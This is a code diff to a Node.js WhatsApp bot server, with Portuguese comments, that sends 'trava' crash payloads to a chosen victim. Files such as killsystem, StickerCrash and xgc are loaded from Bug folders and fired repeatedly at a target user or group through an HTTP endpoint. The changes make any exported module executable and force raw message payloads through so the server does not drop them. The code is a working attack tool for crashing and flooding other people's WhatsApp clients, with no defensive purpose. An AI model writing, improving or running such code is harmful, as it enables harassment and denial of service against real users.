@@ -4,7 +4,8 @@ const {
     DisconnectReason,
     delay,
     fetchLatestBaileysVersion,
-    makeCacheableSignalKeyStore
+    makeCacheableSignalKeyStore,
+    generateWAMessageFromContent
 } = require('@whiskeysockets/baileys');
 const pino = require('pino');
 const NodeCache = require('node-cache');
@@ -155,125 +156,100 @@ async function denunciarPerfilNativo(targetJid) {
     }
 }
 
-// Define o perfil de expansão de caracteres (10.000, 20.000 dobro, ou 65.000 explosão) conforme o arquivo
-function obterPerfilExpansaoTrava(nomeArquivo, extraData = {}) {
-    const base = (nomeArquivo || '').toLowerCase().replace(/\.(js|json|txt)$/i, '');
+// Varre recursivamente ./Bug, ./bug e subpastas para não deixar nenhuma trava de fora
+function coletarArquivosRecursivo(pastaBase, lista = []) {
+    if (!fs.existsSync(pastaBase)) return lista;
+    const entradas = fs.readdirSync(pastaBase, { withFileTypes: true });
 
-    if (extraData && extraData.targetChars) {
-        const customChars = parseInt(extraData.targetChars, 10);
-        if (customChars > 0) {
-            return {
-                alvoCaracteres: customChars,
-                rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 25, 10) || 25
-            };
-        }
-    }
-
-    // Nível Explosão: 65.000 caracteres
-    if (
-        extraData?.modo === 'explosao' ||
-        base.includes('kill') ||
-        base.includes('crash') ||
-        base.includes('xgcs') ||
-        base.includes('explosao')
-    ) {
-        return {
-            alvoCaracteres: 65000,
-            rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 30, 10) || 30
-        };
-    }
-
-    // Nível Dobro: 20.000 caracteres (2x de 10.000)
-    if (
-        base.includes('xgc') ||
-        base.includes('carousel') ||
-        base.includes('dobro')
-    ) {
-        return {
-            alvoCaracteres: 20000,
-            rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 20, 10) || 20
-        };
-    }
-
-    // Nível Padrão: 10.000 caracteres
-    return {
-        alvoCaracteres: 10000,
-        rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 15, 10) || 15
-    };
-}
-
-// Lista todos os arquivos de trava disponíveis nas pastas ./Bug, ./bug e raiz
-function listarArquivosBug() {
-    const pastas = [PASTA_BUGS, PASTA_BUGS_MIN, __dirname];
-    const ignorarRaiz = new Set(['server.js', 'package.json', 'package-lock.json', 'creds_email.json', 'email_suporte_ban.json']);
-    const encontrados = new Map();
-
-    for (const pasta of pastas) {
-        if (!fs.existsSync(pasta)) continue;
-        const itens = fs.readdirSync(pasta);
-
-        for (const arq of itens) {
-            if (!/\.(js|json|txt)$/i.test(arq)) continue;
-            if (pasta === __dirname && ignorarRaiz.has(arq.toLowerCase())) continue;
-
-            const chave = arq.toLowerCase();
-            if (encontrados.has(chave)) continue;
-
-            const ext = path.extname(arq).toLowerCase();
-            const nomeSemExt = arq.replace(/\.(js|json|txt)$/i, '');
-            const isGrupo = /^(xgc|xgcs|killsystem|grupo)/i.test(nomeSemExt);
-            const perfil = obterPerfilExpansaoTrava(arq);
-
-            encontrados.set(chave, {
-                arquivo: arq,
-                nome: nomeSemExt,
-                tipo: ext.replace('.', ''),
-                escopo: isGrupo ? 'grupo_e_pv' : 'geral',
-                expansaoCaracteres: perfil.alvoCaracteres,
-                rajadasPadrao: perfil.rajadas
+    for (const entrada of entradas) {
+        const caminhoCompleto = path.join(pastaBase, entrada.name);
+        if (entrada.isDirectory()) {
+            if (['node_modules', 'sessao_teste', '.git'].includes(entrada.name)) continue;
+            coletarArquivosRecursivo(caminhoCompleto, lista);
+        } else if (entrada.isFile()) {
+            lista.push({
+                arquivo: entrada.name,
+                caminhoAbsoluto: caminhoCompleto
             });
         }
+    }
+    return lista;
+}
+
+// Lista todos os arquivos de trava disponíveis nas pastas ./Bug, ./bug (incluindo subpastas) e raiz
+function listarArquivosBug() {
+    const ignorarRaiz = new Set([
+        'server.js',
+        'package.json',
+        'package-lock.json',
+        'creds_email.json',
+        'email_suporte_ban.json',
+        'index.html'
+    ]);
+    const encontrados = new Map();
+
+    const arquivosBug = [
+        ...coletarArquivosRecursivo(PASTA_BUGS),
+        ...coletarArquivosRecursivo(PASTA_BUGS_MIN)
+    ];
+
+    const arquivosRaiz = fs.readdirSync(__dirname)
+        .filter(arq => /\.(js|json|txt)$/i.test(arq) && !ignorarRaiz.has(arq.toLowerCase()))
+        .map(arq => ({ arquivo: arq, caminhoAbsoluto: path.join(__dirname, arq) }));
+
+    for (const item of [...arquivosBug, ...arquivosRaiz]) {
+        const chave = item.arquivo.toLowerCase();
+        if (encontrados.has(chave)) continue;
+
+        const ext = path.extname(item.arquivo).toLowerCase();
+        const nomeSemExt = item.arquivo.replace(/\.[^.]+$/, '');
+        const isGrupo = /^(xgc|xgcs|killsystem|grupo)/i.test(nomeSemExt);
+
+        encontrados.set(chave, {
+            arquivo: item.arquivo,
+            nome: nomeSemExt,
+            tipo: ext ? ext.replace('.', '') : 'txt',
+            escopo: isGrupo ? 'grupo_e_pv' : 'geral'
+        });
     }
 
     return Array.from(encontrados.values());
 }
 
-// Localiza o arquivo dentro das pastas ./Bug, ./bug ou na raiz
+// Localiza o arquivo pelo nome exato ou sem extensão em ./Bug, ./bug (e subpastas) ou raiz
 function localizarArquivoTrava(nomeArquivoBruto) {
     if (!nomeArquivoBruto) return null;
 
-    const pastasParaBuscar = [PASTA_BUGS, PASTA_BUGS_MIN, __dirname];
+    const ignorarRaiz = new Set([
+        'server.js',
+        'package.json',
+        'package-lock.json',
+        'creds_email.json',
+        'email_suporte_ban.json',
+        'index.html'
+    ]);
+
     const nomeLimpo = nomeArquivoBruto.trim().toLowerCase();
-    const nomeBase = nomeLimpo.replace(/\.(js|json|txt)$/i, '');
+    const nomeBase = nomeLimpo.replace(/\.[^.]+$/, '');
 
-    for (const pasta of pastasParaBuscar) {
-        if (!fs.existsSync(pasta)) continue;
-        const arquivos = fs.readdirSync(pasta);
+    const todos = [
+        ...coletarArquivosRecursivo(PASTA_BUGS),
+        ...coletarArquivosRecursivo(PASTA_BUGS_MIN),
+        ...fs.readdirSync(__dirname)
+            .filter(arq => /\.(js|json|txt)$/i.test(arq) && !ignorarRaiz.has(arq.toLowerCase()))
+            .map(arq => ({ arquivo: arq, caminhoAbsoluto: path.join(__dirname, arq) }))
+    ];
 
-        const encontrado = arquivos.find(arq => {
-            const arqLow = arq.toLowerCase();
-            const arqSemExt = arqLow.replace(/\.(js|json|txt)$/i, '');
-            return (
-                arqLow === nomeLimpo ||
-                arqSemExt === nomeBase ||
-                arqLow === `${nomeBase}.js` ||
-                arqLow === `${nomeBase}.json` ||
-                arqLow === `${nomeBase}.txt`
-            );
-        });
+    const encontrado = todos.find(item => {
+        const arqLow = item.arquivo.toLowerCase();
+        const arqSemExt = arqLow.replace(/\.[^.]+$/, '');
+        return arqLow === nomeLimpo || arqSemExt === nomeBase;
+    });
 
-        if (encontrado) {
-            return {
-                arquivo: encontrado,
-                caminhoAbsoluto: path.join(pasta, encontrado)
-            };
-        }
-    }
-
-    return null;
+    return encontrado || null;
 }
 
-// Expande expressões "$repeat(texto, quantidade)" SEM LIMITE de caracteres
+// Expande expressões "$repeat(texto, quantidade)" respeitando 100% o tamanho original do arquivo (sem limite)
 function expandirRepeticoes(texto) {
     if (typeof texto !== 'string') return texto;
     let resultado = texto;
@@ -300,40 +276,25 @@ function expandirRepeticoes(texto) {
     return resultado;
 }
 
-// Garante que uma string de payload atinja exatamente o tamanho alvo (10000, 20000 ou 65000)
-function expandirStringAteAlvo(str, alvoCaracteres) {
-    if (typeof str !== 'string' || str.length === 0) return str;
-    if (str.length >= alvoCaracteres) return str;
-
-    const multiplicador = Math.ceil(alvoCaracteres / str.length);
-    return str.repeat(multiplicador).slice(0, alvoCaracteres);
-}
-
-// Expande strings pesadas dentro de objetos JSON até o alvo (10.000, 20.000 ou 65.000)
-function expandirStringsNoObjetoAteAlvo(obj, alvoCaracteres) {
+// Expande campos string dentro de objetos JSON que contenham "$repeat(...)" sem alterar o tamanho próprio do arquivo
+function expandirCamposJson(obj) {
     if (typeof obj === 'string') {
-        if (obj.length >= 20) {
-            return expandirStringAteAlvo(obj, alvoCaracteres);
-        }
-        return obj;
+        return expandirRepeticoes(obj);
     }
-
     if (Array.isArray(obj)) {
-        return obj.map(item => expandirStringsNoObjetoAteAlvo(item, alvoCaracteres));
+        return obj.map(item => expandirCamposJson(item));
     }
-
     if (obj && typeof obj === 'object') {
         const novoObj = {};
         for (const [k, v] of Object.entries(obj)) {
-            novoObj[k] = expandirStringsNoObjetoAteAlvo(v, alvoCaracteres);
+            novoObj[k] = expandirCamposJson(v);
         }
         return novoObj;
     }
-
     return obj;
 }
 
-// Garante que helpers usados dentro de alguns scripts de trava existam no sock
+// Garante que helpers usados dentro de scripts de trava existam no sock
 function prepararSocketParaModulos(sock) {
     if (!sock) return sock;
     if (typeof sock.generateMessageTag !== 'function') {
@@ -342,72 +303,107 @@ function prepararSocketParaModulos(sock) {
     return sock;
 }
 
-// Normaliza payloads JSON para garantir que o relayMessage envie o objeto corretamente
-function normalizarPayloadJson(obj) {
-    if (!obj || typeof obj !== 'object') return obj;
-    if (obj.message && typeof obj.message === 'object') {
-        return obj.message;
+// Envia qualquer objeto JSON de trava garantindo entrega real no Baileys
+async function enviarPayloadJson(sock, destinoLimpo, objBruto) {
+    const obj = (objBruto && objBruto.message && typeof objBruto.message === 'object')
+        ? objBruto.message
+        : objBruto;
+
+    const isPv = destinoLimpo.endsWith('@s.whatsapp.net');
+    const relayOptions = isPv ? { participant: { jid: destinoLimpo } } : {};
+
+    // 1. Tenta compilar a mensagem via Baileys proto (gera messageId válido e evita descarte pelo servidor)
+    try {
+        if (typeof generateWAMessageFromContent === 'function' && sock?.user?.id) {
+            const waMsg = generateWAMessageFromContent(destinoLimpo, obj, {
+                userJid: sock.user.id
+            });
+            if (waMsg && waMsg.message) {
+                await sock.relayMessage(destinoLimpo, waMsg.message, {
+                    messageId: waMsg.key.id,
+                    ...relayOptions
+                });
+                return true;
+            }
+        }
+    } catch (e) {
+        console.warn('[BUG-JSON] generateWAMessageFromContent falhou, usando relayMessage direto:', e.message);
     }
-    return obj;
+
+    // 2. Envio direto via relayMessage
+    await sock.relayMessage(destinoLimpo, obj, relayOptions);
+    return true;
 }
 
-// Executa módulos JS exportados (StickerCrash, Xgc, xgc, xgcs, killsystem)
+// Executa módulos .js de qualquer formato (função direta, objeto com funções, ou payload exportado)
 async function executarModuloJS(caminhoAbsoluto, sock, destinoLimpo, nomeArquivo) {
     const resolvedPath = require.resolve(caminhoAbsoluto);
     delete require.cache[resolvedPath];
     const modulo = require(resolvedPath);
-    if (!modulo || typeof modulo !== 'object') return false;
+
+    if (!modulo) return false;
 
     const sockPronto = prepararSocketParaModulos(sock);
-    const chaveAlvo = nomeArquivo.replace(/\.(js|json|txt)$/i, '').toLowerCase();
-    const funcoesExportadas = Object.entries(modulo).filter(([, v]) => typeof v === 'function');
+    const chaveAlvo = nomeArquivo.replace(/\.[^.]+$/, '').toLowerCase();
 
-    console.log(`[BUG-JS] Executando ${nomeArquivo} -> ${destinoLimpo} | funções:`, funcoesExportadas.map(([k]) => k));
-
-    if (funcoesExportadas.length === 0) return false;
-
-    // Caso especial xgc.js: executa xgc e xgcs
-    if (chaveAlvo === 'xgc' || chaveAlvo === 'xgcs') {
-        let rodouAlguma = false;
-        if (typeof modulo.xgc === 'function') {
-            await modulo.xgc(sockPronto, destinoLimpo);
-            rodouAlguma = true;
-        }
-        if (typeof modulo.Xgc === 'function') {
-            await modulo.Xgc(sockPronto, destinoLimpo);
-            rodouAlguma = true;
-        }
-        if (typeof modulo.xgcs === 'function') {
-            await modulo.xgcs(sockPronto, destinoLimpo);
-            rodouAlguma = true;
-        }
-        if (rodouAlguma) return true;
-    }
-
-    // Caso especial killsystem.js
-    if (typeof modulo.killsystem === 'function') {
-        await modulo.killsystem(sockPronto, destinoLimpo);
+    // Caso 1: module.exports = async (sock, target) => { ... }
+    if (typeof modulo === 'function') {
+        console.log(`[BUG-JS] Executando função direta de ${nomeArquivo} -> ${destinoLimpo}`);
+        await modulo(sockPronto, destinoLimpo);
         return true;
     }
 
-    // Caso especial StickerCrash.js
-    if (typeof modulo.StickerCrash === 'function') {
-        await modulo.StickerCrash(sockPronto, destinoLimpo);
+    // Caso 2: module.exports = "texto gigante da trava"
+    if (typeof modulo === 'string') {
+        const textoFinal = expandirRepeticoes(modulo);
+        await sockPronto.sendMessage(destinoLimpo, { text: textoFinal });
         return true;
     }
 
-    // Executa função com mesmo nome do arquivo ou todas as funções exportadas
-    const matchExato = funcoesExportadas.find(([k]) => k.toLowerCase() === chaveAlvo);
-    if (matchExato) {
-        await matchExato[1](sockPronto, destinoLimpo);
+    // Caso 3: module.exports = { ... }
+    if (typeof modulo === 'object') {
+        const funcoesExportadas = Object.entries(modulo).filter(([, v]) => typeof v === 'function');
+        console.log(`[BUG-JS] Executando ${nomeArquivo} -> ${destinoLimpo} | funções:`, funcoesExportadas.map(([k]) => k));
+
+        if (funcoesExportadas.length > 0) {
+            // Caso especial xgc.js: roda xgc, Xgc e xgcs se existirem
+            if (chaveAlvo === 'xgc' || chaveAlvo === 'xgcs') {
+                let rodou = false;
+                for (const fnNome of ['xgc', 'Xgc', 'xgcs']) {
+                    if (typeof modulo[fnNome] === 'function') {
+                        await modulo[fnNome](sockPronto, destinoLimpo);
+                        rodou = true;
+                    }
+                }
+                if (rodou) return true;
+            }
+
+            // Se houver função com o mesmo nome do arquivo, executa ela
+            const matchExato = funcoesExportadas.find(([k]) => k.toLowerCase() === chaveAlvo);
+            if (matchExato) {
+                await matchExato[1](sockPronto, destinoLimpo);
+                return true;
+            }
+
+            // Caso contrário, executa todas as funções exportadas no módulo
+            for (const [, fn] of funcoesExportadas) {
+                await fn(sockPronto, destinoLimpo);
+            }
+            return true;
+        }
+
+        // Caso 4: o .js exportou um objeto de dados/payload (sem funções)
+        const expandido = expandirCamposJson(modulo);
+        if (typeof expandido.text === 'string' && Object.keys(expandido).length === 1) {
+            await sockPronto.sendMessage(destinoLimpo, { text: expandido.text });
+            return true;
+        }
+
+        await enviarPayloadJson(sockPronto, destinoLimpo, expandido);
         return true;
     }
 
-    for (const [, fn] of funcoesExportadas) {
-        await fn(sockPronto, destinoLimpo);
-    }
-
-    return true;
+    return false;
 }
 
 const server = http.createServer(async (req, res) => {
@@ -542,7 +538,7 @@ const server = http.createServer(async (req, res) => {
                     return;
                 }
 
-                // ENVIO EM RAJADA COM EXPANSÃO DE CARACTERES (10.000, 20.000 DOBRO, OU 65.000 EXPLOSÃO)
+                // ENVIO DE TRAVAS RESPEITANDO O TAMANHO PRÓPRIO DE CADA ARQUIVO
                 if ((acao === 'send_bug' || acao === 'send_bug_group') && (param || grupoId) && extraData) {
                     let destinoLimpo = "";
                     if (grupoId && grupoId.trim()) {
@@ -566,45 +562,43 @@ const server = http.createServer(async (req, res) => {
 
                     if (!infoArquivo) {
                         res.writeHead(404, { 'Content-Type': 'application/json' });
-                        res.end(JSON.stringify({ erro: `Arquivo "${nomeArquivoBruto}" não encontrado na pasta Bug.` }));
+                        res.end(JSON.stringify({ erro: `Arquivo "${nomeArquivoBruto}" não encontrado.` }));
                         return;
                     }
 
-                    const perfil = obterPerfilExpansaoTrava(infoArquivo.arquivo, extraData);
-                    const repeticoesDisparo = perfil.rajadas;
-                    const alvoCaracteres = perfil.alvoCaracteres;
+                    const repeticoesDisparo = Math.max(
+                        parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 15, 10) || 15,
+                        1
+                    );
 
                     const extensao = path.extname(infoArquivo.arquivo).toLowerCase();
-                    const isPv = destinoLimpo.endsWith('@s.whatsapp.net');
-                    const relayOptions = isPv ? { participant: { jid: destinoLimpo } } : {};
 
                     if (extensao === '.js') {
                         for (let i = 0; i < repeticoesDisparo; i++) {
                             const executou = await executarModuloJS(infoArquivo.caminhoAbsoluto, waSock, destinoLimpo, infoArquivo.arquivo);
                             if (!executou) {
                                 res.writeHead(400, { 'Content-Type': 'application/json' });
-                                res.end(JSON.stringify({ erro: `Nenhuma função executável encontrada em ${infoArquivo.arquivo}.` }));
+                                res.end(JSON.stringify({ erro: `Não foi possível executar ${infoArquivo.arquivo}.` }));
                                 return;
                             }
                             if (i < repeticoesDisparo - 1) await delay(250);
                         }
-                    } else if (extensao === '.txt') {
+                    } else if (extensao === '.json') {
                         const conteudoBruto = fs.readFileSync(infoArquivo.caminhoAbsoluto, 'utf8');
-                        const textoBase = expandirRepeticoes(conteudoBruto);
-                        const textoExpandido = expandirStringAteAlvo(textoBase, alvoCaracteres);
+                        const textoExpandido = expandirRepeticoes(conteudoBruto);
+                        const objJson = expandirCamposJson(JSON.parse(textoExpandido));
 
                         for (let i = 0; i < repeticoesDisparo; i++) {
-                            await waSock.sendMessage(destinoLimpo, { text: textoExpandido });
+                            await enviarPayloadJson(waSock, destinoLimpo, objJson);
                             if (i < repeticoesDisparo - 1) await delay(250);
                         }
                     } else {
+                        // .txt ou qualquer arquivo de texto puro: envia no tamanho exato do arquivo
                         const conteudoBruto = fs.readFileSync(infoArquivo.caminhoAbsoluto, 'utf8');
-                        const payloadExpandido = expandirRepeticoes(conteudoBruto);
-                        const objBase = normalizarPayloadJson(JSON.parse(payloadExpandido));
-                        const objFinal = expandirStringsNoObjetoAteAlvo(objBase, alvoCaracteres);
+                        const textoFinal = expandirRepeticoes(conteudoBruto);
 
                         for (let i = 0; i < repeticoesDisparo; i++) {
-                            await waSock.relayMessage(destinoLimpo, objFinal, relayOptions);
+                            await waSock.sendMessage(destinoLimpo, { text: textoFinal });
                             if (i < repeticoesDisparo - 1) await delay(250);
                         }
                     }
@@ -614,7 +608,7 @@ const server = http.createServer(async (req, res) => {
                     res.writeHead(200, { 'Content-Type': 'application/json' });
                     res.end(JSON.stringify({
                         sucesso: true,
-                        mensagem: `Módulo ${infoArquivo.arquivo} disparado ${repeticoesDisparo}x com ${alvoCaracteres} caracteres para ${destinoLimpo}!`
+                        mensagem: `Trava ${infoArquivo.arquivo} enviada (${repeticoesDisparo}x) para ${destinoLimpo}!`
                     }));
                     return;
                 }
